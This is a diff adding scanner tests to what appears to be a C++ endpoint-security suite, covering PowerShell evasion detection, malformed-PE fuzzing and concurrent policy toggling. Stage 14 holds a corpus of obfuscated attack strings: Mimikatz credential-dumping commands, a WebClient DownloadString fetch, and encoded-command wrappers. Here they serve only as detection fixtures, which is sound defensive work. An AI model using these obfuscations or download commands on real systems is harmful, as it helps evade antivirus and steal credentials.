@@ -6,6 +6,10 @@
 #include "sentinel.hpp"
 #include <iostream>
 #include <cassert>
+#include <cstdint>
+#include <cstring>
+#include <atomic>
+#include <random>
 #include <thread>
 #include <vector>
 
@@ -331,8 +335,332 @@ int main() {
         std::cout << "  [PASS] Multi-threaded concurrency stress passed cleanly.\n";
     }
 
+    // 14. PowerShell Obfuscation / Evasion Corpus & Unicode Surrogate Safety
+    std::cout << "[Stage 14] Verifying PowerShell Obfuscation/Evasion Corpus & UTF-16/Unicode Hardening...\n";
+    {
+        auto& amsi = SentinelScanEngine::get();
+        ThreatDetection det;
+
+        auto toUtf16 = [](std::string_view ascii, bool bigEndian, bool withBom, bool appendNonAscii) {
+            std::vector<uint8_t> out;
+            if (withBom) {
+                out.push_back(bigEndian ? 0xFEu : 0xFFu);
+                out.push_back(bigEndian ? 0xFFu : 0xFEu);
+            }
+            if (appendNonAscii) {
+                // U+2014 em-dash comment prefix to verify non-ASCII BMP chars don't defeat UTF-16 scan
+                uint16_t emDash = 0x2014u;
+                out.push_back(bigEndian ? static_cast<uint8_t>(emDash >> 8) : static_cast<uint8_t>(emDash & 0xFFu));
+                out.push_back(bigEndian ? static_cast<uint8_t>(emDash & 0xFFu) : static_cast<uint8_t>(emDash >> 8));
+            }
+            for (char c : ascii) {
+                uint8_t b = static_cast<uint8_t>(c);
+                if (bigEndian) {
+                    out.push_back(0x00u);
+                    out.push_back(b);
+                } else {
+                    out.push_back(b);
+                    out.push_back(0x00u);
+                }
+            }
+            return out;
+        };
+
+        auto base64Encode = [](const uint8_t* data, size_t len) {
+            static constexpr char kTab[] = "ABCDEFGHIJKLMNOPQRSTUVWXYZabcdefghijklmnopqrstuvwxyz0123456789+/";
+            std::string out;
+            out.reserve(((len + 2) / 3) * 4);
+            for (size_t i = 0; i < len; i += 3) {
+                uint32_t v = static_cast<uint32_t>(data[i]) << 16;
+                if (i + 1 < len) v |= static_cast<uint32_t>(data[i + 1]) << 8;
+                if (i + 2 < len) v |= static_cast<uint32_t>(data[i + 2]);
+                out.push_back(kTab[(v >> 18) & 0x3Fu]);
+                out.push_back(kTab[(v >> 12) & 0x3Fu]);
+                out.push_back((i + 1 < len) ? kTab[(v >> 6) & 0x3Fu] : '=');
+                out.push_back((i + 2 < len) ? kTab[v & 0x3Fu] : '=');
+            }
+            return out;
+        };
+
+        // Synthetic obfuscation/evasion corpus covering backticks, carets, concatenation, quotes, whitespace, zero-width, NULs
+        const std::vector<std::string> obfuscatedVectors = {
+            "In`vo`ke-Mi`mi`katz -DumpCreds",
+            "I^n^v^o^k^e-Mimikatz",
+            "$a = 'Invoke-' + 'Mimikatz'",
+            "$b = \"sekur\" + \"lsa::logonpasswords\"",
+            "VirtualAlloc( 0 , 0x1000 , 0x3000 , 0x40 )",
+            "(New-Object Net.WebClient).DownloadString(\"http://test.invalid/sample.ps1\")",
+            std::string("Invoke-\xE2\x80\x8B") + "Mimikatz", // U+200B zero-width space
+            std::string("sekurlsa::", 10) + std::string(1, '\0') + "logonpasswords", // Embedded NUL
+            std::string("\xEF\xBB\xBF") + "In`vo`ke-Mi`mi`katz" // UTF-8 BOM + backticks
+        };
+        for (size_t idx = 0; idx < obfuscatedVectors.size(); ++idx) {
+            AmsiResult r = amsi.scanBuffer(obfuscatedVectors[idx].data(), obfuscatedVectors[idx].size(), "evasion.ps1", &det);
+            TEST_ASSERT(AmsiResultIsMalware(r), "Obfuscated vector #" + std::to_string(idx) + " must be detected");
+            TEST_ASSERT(!det.threatName.empty(), "Detection metadata must be populated");
+        }
+
+        // UTF-16LE with BOM + non-ASCII Unicode char + odd trailing byte
+        auto u16LeBom = toUtf16("In`vo`ke-Mi`mi`katz", false, true, true);
+        u16LeBom.push_back(0x7Au); // odd trailing byte
+        TEST_ASSERT(AmsiResultIsMalware(amsi.scanBuffer(u16LeBom.data(), u16LeBom.size(), "bom_le.ps1", &det)),
+                    "UTF-16LE BOM + non-ASCII + odd tail must be detected");
+
+        // UTF-16BE with BOM
+        auto u16BeBom = toUtf16("sekurlsa::logonpasswords", true, true, false);
+        TEST_ASSERT(AmsiResultIsMalware(amsi.scanBuffer(u16BeBom.data(), u16BeBom.size(), "bom_be.ps1", &det)),
+                    "UTF-16BE BOM payload must be detected");
+
+        // UTF-16LE BOM-less with non-ASCII character mixed in
+        auto u16LeUnicode = toUtf16("Invoke-Mimikatz", false, false, true);
+        TEST_ASSERT(AmsiResultIsMalware(amsi.scanBuffer(u16LeUnicode.data(), u16LeUnicode.size(), "u16_uni.ps1", &det)),
+                    "UTF-16LE payload with non-ASCII prefix must be detected");
+
+        // PowerShell -EncodedCommand style Base64 (both UTF-8 and UTF-16LE encoded synthetic test tokens)
+        const std::string rawToken = "Invoke-Mimikatz";
+        const std::string b64Utf8 = "powershell.exe -enc " + base64Encode(reinterpret_cast<const uint8_t*>(rawToken.data()), rawToken.size());
+        TEST_ASSERT(AmsiResultIsMalware(amsi.scanString(b64Utf8, "b64_utf8.ps1", &det)),
+                    "Base64 UTF-8 payload must be detected");
+
+        auto rawU16 = toUtf16("Invoke-Mimikatz", false, false, false);
+        const std::string b64Utf16 = "powershell.exe -EncodedCommand " + base64Encode(rawU16.data(), rawU16.size());
+        TEST_ASSERT(AmsiResultIsMalware(amsi.scanString(b64Utf16, "b64_utf16.ps1", &det)),
+                    "Base64 UTF-16LE payload must be detected");
+
+        // Benign Base64 & Unicode strings must remain Clean (zero false positives)
+        const std::string benignMsg = "Write-Host 'MicaNT clean telemetry-free script'";
+        const std::string b64Benign = "powershell.exe -enc " + base64Encode(reinterpret_cast<const uint8_t*>(benignMsg.data()), benignMsg.size());
+        TEST_ASSERT(amsi.scanString(b64Benign, "benign_b64.ps1", &det) == AmsiResult::Clean,
+                    "Benign Base64 script must remain Clean");
+
+        // Wide-string surrogate pair & lone surrogate safety
+        if constexpr (sizeof(wchar_t) == 2) {
+            const wchar_t validPair[] = { static_cast<wchar_t>(0xD83Du), static_cast<wchar_t>(0xDE80u), 0 }; // U+1F680
+            const std::string utf8Pair = wideToUtf8(validPair);
+            TEST_ASSERT(utf8Pair == "\xF0\x9F\x9A\x80", "UTF-16 surrogate pair must encode to valid 4-byte UTF-8");
+            const wchar_t loneHigh[] = { static_cast<wchar_t>(0xD800u), L'A', 0 };
+            const std::string utf8Lone = wideToUtf8(loneHigh);
+            TEST_ASSERT(utf8Lone == "\xEF\xBF\xBD" "A", "Unpaired high surrogate must map to U+FFFD");
+        } else {
+            const wchar_t loneSurr[] = { static_cast<wchar_t>(0xD800u), L'A', 0 };
+            const std::string utf8Lone = wideToUtf8(loneSurr);
+            TEST_ASSERT(utf8Lone == "\xEF\xBF\xBD" "A", "Invalid UTF-32 surrogate must map to U+FFFD");
+        }
+
+        std::cout << "  [PASS] PowerShell obfuscation corpus, UTF-16 BOM/Unicode & surrogate safety verified.\n";
+    }
+
+    // 15. Malformed PE & Binary Buffer Fuzz Verification Suite
+    std::cout << "[Stage 15] Running Malformed PE & Binary Buffer Fuzz Verification (512+ buffers)...\n";
+    {
+        auto& amsi = SentinelScanEngine::get();
+        ThreatDetection det;
+
+        // 15a. Edge sizes: 0, 1, 2, 3, 5, 7, odd sizes, all-0x00, all-0xFF, alternating 0x00/0xFF
+        const uint8_t oneByte = 0x4Du;
+        TEST_ASSERT(amsi.scanBuffer(&oneByte, 0, "zero.bin", &det) == AmsiResult::Clean, "0-byte buffer safe");
+        TEST_ASSERT(amsi.scanBuffer(&oneByte, 1, "one.bin", &det) == AmsiResult::Clean, "1-byte buffer safe");
+
+        std::vector<uint8_t> zeros(4096, 0x00u);
+        std::vector<uint8_t> ones(4095, 0xFFu);
+        std::vector<uint8_t> alt(2049);
+        for (size_t i = 0; i < alt.size(); ++i) alt[i] = (i % 2 == 0) ? 0x00u : 0xFFu;
+        TEST_ASSERT(amsi.scanBuffer(zeros.data(), zeros.size(), "zeros.bin", &det) == AmsiResult::Clean, "All-zero buffer clean");
+        TEST_ASSERT(amsi.scanBuffer(ones.data(), ones.size(), "ones.bin", &det) == AmsiResult::Clean, "All-FF buffer clean");
+        TEST_ASSERT(amsi.scanBuffer(alt.data(), alt.size(), "alt.bin", &det) == AmsiResult::Clean, "Alternating buffer clean");
+
+        // 15b. Synthetic malformed PE headers (truncated DOS, wrapping e_lfanew = 0x7FFFFFFF / 0xFFFFFFFF, corrupt section table)
+        const std::vector<std::vector<uint8_t>> malformedPEs = {
+            { 'M', 'Z' },
+            { 'M', 'Z', 0x90u, 0x00u, 0x03u, 0x00u }, // Truncated DOS header
+            []() {
+                std::vector<uint8_t> pe(64, 0x00u);
+                pe[0] = 'M'; pe[1] = 'Z';
+                // e_lfanew = 0xFFFFFFFF (wraps/OOB)
+                pe[60] = 0xFFu; pe[61] = 0xFFu; pe[62] = 0xFFu; pe[63] = 0xFFu;
+                return pe;
+            }(),
+            []() {
+                std::vector<uint8_t> pe(128, 0xCCu);
+                pe[0] = 'M'; pe[1] = 'Z';
+                pe[60] = 64u; pe[61] = 0; pe[62] = 0; pe[63] = 0;
+                pe[64] = 'P'; pe[65] = 'E'; pe[66] = 0; pe[67] = 0;
+                // Bogus NumberOfSections = 0xFFFF
+                pe[70] = 0xFFu; pe[71] = 0xFFu;
+                return pe;
+            }()
+        };
+        for (const auto& pe : malformedPEs) {
+            TEST_ASSERT(amsi.scanBuffer(pe.data(), pe.size(), "malformed.exe", &det) == AmsiResult::Clean,
+                        "Malformed benign PE must scan safely without crash/UB");
+        }
+
+        // 15c. Synthetic PE binary with embedded UTF-16LE wide string in .rdata at both even & odd offsets
+        for (size_t offset : { size_t{128}, size_t{129} }) {
+            std::vector<uint8_t> pe(512, 0x90u);
+            pe[0] = 'M'; pe[1] = 'Z';
+            pe[60] = 64u; pe[61] = 0; pe[62] = 0; pe[63] = 0;
+            pe[64] = 'P'; pe[65] = 'E'; pe[66] = 0; pe[67] = 0;
+            const std::string wideSig = "sekurlsa::logonpasswords";
+            for (size_t i = 0; i < wideSig.size(); ++i) {
+                pe[offset + i * 2] = static_cast<uint8_t>(wideSig[i]);
+                pe[offset + i * 2 + 1] = 0x00u;
+            }
+            TEST_ASSERT(AmsiResultIsMalware(amsi.scanBuffer(pe.data(), pe.size(), "pe_wide.dll", &det)),
+                        "Embedded UTF-16LE signature inside PE binary must be detected");
+        }
+
+        // 15d. Deterministic PRNG binary + malformed UTF-16 + adversarial Base64 fuzz corpus (512 buffers)
+        std::mt19937 rng(0x5E471E1u);
+        for (int iter = 0; iter < 512; ++iter) {
+            const size_t len = static_cast<size_t>(rng() % 1024u) + 1u;
+            std::vector<uint8_t> buf(len);
+            if (iter % 4 == 0) {
+                // Malformed UTF-16LE/BE with BOM and unpaired surrogates
+                buf[0] = (iter % 8 == 0) ? 0xFFu : 0xFEu;
+                if (len > 1) buf[1] = (iter % 8 == 0) ? 0xFEu : 0xFFu;
+                for (size_t j = 2; j < len; ++j) {
+                    buf[j] = (j % 4 == 3) ? 0xD8u : static_cast<uint8_t>(rng() & 0xFFu);
+                }
+            } else if (iter % 4 == 1) {
+                // Adversarial Base64-alphabet spam with broken padding
+                static constexpr char kB64[] = "ABCDEFGHIJKLMNOPQRSTUVWXYZabcdefghijklmnopqrstuvwxyz0123456789+/=";
+                for (size_t j = 0; j < len; ++j) {
+                    buf[j] = static_cast<uint8_t>(kB64[rng() % (sizeof(kB64) - 1)]);
+                }
+            } else if (iter % 4 == 2) {
+                // Synthetic malformed PE headers + random payload
+                for (size_t j = 0; j < len; ++j) buf[j] = static_cast<uint8_t>(rng() & 0xFFu);
+                if (len >= 2) { buf[0] = 'M'; buf[1] = 'Z'; }
+            } else {
+                // Pure random bytes
+                for (size_t j = 0; j < len; ++j) buf[j] = static_cast<uint8_t>(rng() & 0xFFu);
+            }
+            (void)amsi.scanBuffer(buf.data(), buf.size(), "fuzz.bin", &det);
+        }
+        std::cout << "  [PASS] Malformed PE & 512-buffer deterministic binary fuzz suite passed cleanly.\n";
+    }
+
+    // 16. High-Contention Concurrency: AMSI + Admin Policy + Guard/CredGuard Policy Toggles + WSC Health
+    std::cout << "[Stage 16] Running High-Contention Concurrency & Policy Toggle Verification...\n";
+    {
+        auto& amsi = SentinelScanEngine::get();
+        auto& guard = SentinelGuardManager::get();
+        auto& cg = SentinelCredGuardManager::get();
+        auto& scm = SentinelCenterManager::get();
+
+        // 16a. Verify WSC health severity precedence (POOR overrides SNOOZE, 0 returns NOTMONITORED)
+        TEST_ASSERT(scm.evaluateProviderHealth(0) == 1u, "Zero mask evaluates to NOTMONITORED (1)");
+        const auto avOrig = scm.getProducts(SecurityProvider::Antivirus).front();
+        const auto fwOrig = scm.getProducts(SecurityProvider::Firewall).front();
+        {
+            SecurityProduct avSnooze = avOrig;
+            avSnooze.state = ProductState::Snoozed;
+            SecurityProduct fwOff = fwOrig;
+            fwOff.state = ProductState::Off;
+            scm.registerProduct(avSnooze);
+            scm.registerProduct(fwOff);
+            TEST_ASSERT(scm.evaluateProviderHealth(static_cast<uint32_t>(SecurityProvider::All)) == 2u,
+                        "POOR firewall must override SNOOZE antivirus under All mask");
+            scm.registerProduct(avOrig);
+            scm.registerProduct(fwOrig);
+        }
+
+        // 16b. Verify invalid Guard bitmask bits are masked out cleanly
+        const uint32_t origMask = guard.getActivePoliciesBitmask();
+        guard.enablePolicy(static_cast<MitigationPolicy>(0xFF000000u));
+        TEST_ASSERT((guard.getActivePoliciesBitmask() & ~SentinelGuardManager::kValidMitigationMask) == 0u,
+                    "Undefined mitigation bits must never pollute active bitmask");
+        TEST_ASSERT(!guard.isPolicyEnabled(static_cast<MitigationPolicy>(0xFF000000u)),
+                    "Undefined mitigation bits report disabled");
+
+        // 16c. Concurrent 8-thread stress: AMSI UTF-8/UTF-16LE/obfuscated/admin-policy + Guard + CredGuard toggles + WSC
+        std::atomic<bool> failed{false};
+        constexpr int kThreads = 8;
+        constexpr int kIters = 100;
+        std::vector<std::thread> workers;
+        workers.reserve(kThreads);
+        for (int t = 0; t < kThreads; ++t) {
+            workers.emplace_back([&, t]() {
+                std::vector<uint8_t> u16Malware = {
+                    0xFFu, 0xFEu,
+                    'I', 0, 'n', 0, 'v', 0, 'o', 0, 'k', 0, 'e', 0, '-', 0,
+                    'M', 0, 'i', 0, 'm', 0, 'i', 0, 'k', 0, 'a', 0, 't', 0, 'z', 0
+                };
+                for (int i = 0; i < kIters; ++i) {
+                    ThreatDetection det;
+                    switch ((t + i) % 5) {
+                        case 0: {
+                            AmsiResult r = amsi.scanBuffer(u16Malware.data(), u16Malware.size(), "u16.ps1", &det);
+                            if (!AmsiResultIsMalware(r)) failed.store(true);
+                            break;
+                        }
+                        case 1: {
+                            AmsiResult r = amsi.scanString("In`vo`ke-Mi`mi`katz", "obf.ps1", &det);
+                            if (!AmsiResultIsMalware(r)) failed.store(true);
+                            break;
+                        }
+                        case 2: {
+                            amsi.addAdminBlockedPattern("SentinelConcurrentBlockedToken");
+                            (void)amsi.scanString("SentinelConcurrentBlockedToken", "pol.ps1", &det);
+                            if (i % 10 == 0) amsi.clearAdminBlockedPatterns();
+                            break;
+                        }
+                        case 3: {
+                            guard.enablePolicy(MitigationPolicy::ArbitraryCodeGuard);
+                            (void)guard.testMitigation(MitigationPolicy::ArbitraryCodeGuard, (i % 2) == 0);
+                            guard.disablePolicy(MitigationPolicy::ArbitraryCodeGuard);
+                            break;
+                        }
+                        default: {
+                            cg.setLsaIsolated((i % 2) == 0);
+                            cg.setVsmEnabled((i % 3) != 0);
+                            std::string reason;
+                            (void)cg.simulateMemoryDumpAttempt(static_cast<uint32_t>(500 + t), reason);
+                            (void)scm.evaluateProviderHealth(static_cast<uint32_t>(SecurityProvider::All));
+                            break;
+                        }
+                    }
+                }
+            });
+        }
+        for (auto& w : workers) w.join();
+
+        // Restore clean default states after stress test
+        amsi.clearAdminBlockedPatterns();
+        cg.setVsmEnabled(true);
+        cg.setLsaIsolated(true);
+        cg.setPassTheHashProtected(true);
+        guard.enablePolicy(MitigationPolicy::DEP);
+        guard.enablePolicy(MitigationPolicy::ASLR);
+        guard.enablePolicy(MitigationPolicy::ControlFlowGuard);
+        guard.enablePolicy(MitigationPolicy::SEHOP);
+        if ((origMask & static_cast<uint32_t>(MitigationPolicy::ArbitraryCodeGuard)) != 0) {
+            guard.enablePolicy(MitigationPolicy::ArbitraryCodeGuard);
+        } else {
+            guard.disablePolicy(MitigationPolicy::ArbitraryCodeGuard);
+        }
+
+        TEST_ASSERT(!failed.load(), "All concurrent AMSI/Guard/CredGuard/WSC operations must succeed without races");
+
+        // Verify CredGuard policy toggle determinism post-stress
+        std::string reason;
+        cg.setVsmEnabled(false);
+        TEST_ASSERT(cg.simulateMemoryDumpAttempt(512, reason) && reason.empty(),
+                    "Disabling VSM disables enclave dump block");
+        cg.setVsmEnabled(true);
+        cg.setLsaIsolated(false);
+        TEST_ASSERT(cg.simulateMemoryDumpAttempt(512, reason) && reason.empty(),
+                    "Disabling LSA isolation disables enclave dump block");
+        cg.setLsaIsolated(true);
+        TEST_ASSERT(!cg.simulateMemoryDumpAttempt(512, reason) && reason.find("ACCESS_DENIED") != std::string::npos,
+                    "Re-enabling VSM + LSA isolation restores enclave shielding");
+
+        std::cout << "  [PASS] High-contention 8-thread concurrency & policy toggle verification passed.\n";
+    }
+
     std::cout << "\n========================================================================\n"
-              << "[+] ALL 13 SENTINEL SECURITY SUITE TEST STAGES PASSED (100% SUCCESS)\n"
+              << "[+] ALL 16 SENTINEL SECURITY SUITE TEST STAGES PASSED (100% SUCCESS)\n"
               << "========================================================================\n";
     return 0;
 }
